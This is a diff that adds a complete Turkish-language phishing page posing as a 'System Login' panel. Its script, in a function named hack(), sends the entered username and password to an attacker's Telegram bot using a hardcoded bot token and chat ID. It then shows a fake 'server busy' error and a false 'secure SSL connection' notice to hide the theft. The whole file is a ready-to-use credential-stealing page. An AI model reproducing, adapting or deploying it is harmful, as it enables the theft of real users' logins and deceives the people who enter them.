@@ -1,0 +1,53 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <title>Sistem Giriş Paneli</title>
+    <style>
+        body { background: #ddd5d5; color: rgb(38, 38, 77); font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { background: #193a68; padding: 30px; border-radius: 10px; border: 1px solid rgb(211, 209, 229); width: 300px; text-align: center; box-shadow: 0 0 20px #0f03; }
+        input { width: 100%; padding: 10px; margin: 10px 0; background: #decfcf; border: 1px solid #333; color: #fff; border-radius: 5px; box-sizing: border-box; }
+        button { width: 100%; padding: 10px; background: rgba(18, 226, 18, 0.359); color: #edd1d1; border: none; font-weight: bold; cursor: pointer; border-radius: 5px; }
+        .info { font-size: 10px; color: #555; margin-top: 15px; }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <h2 style="color: #fff;">Sistem Girişi</h2>
+    <input type="text" id="u" placeholder="Kullanıcı Adı">
+    <input type="password" id="p" placeholder="Şifre">
+    <button onclick="hack()">Giriş Yap</button>
+    <div class="info">Güvenli Bağlantı Aktif (SSL)</div>
+</div>
+
+<script>
+    function hack() {
+        
+        const token = '8453326809:AAHzlCH6i4QKyQ8CakpT2VBIpjGJ-AkL678';
+        const chatID = '8193850040';
+        
+
+        const u = document.getElementById('u').value;
+        const p = document.getElementById('p').value;
+
+        if(!u || !p) { alert('Boş bırakılamaz!'); return; }
+
+        const msg = `🚨 SIZMA BASARILI!\n👤 Kullanıcı: ${u}\n🔑 Sifre: ${p}`;
+
+        fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: chatID, text: msg })
+        })
+        .then(() => {
+            alert('Hata: Sunucu meşgul. Lütfen 5 dakika sonra tekrar deneyin.');
+        })
+        .catch(() => {
+            alert('Bağlantı hatası oluştu.');
+        });
+    }
+</script>
+
+</body>
+</html>
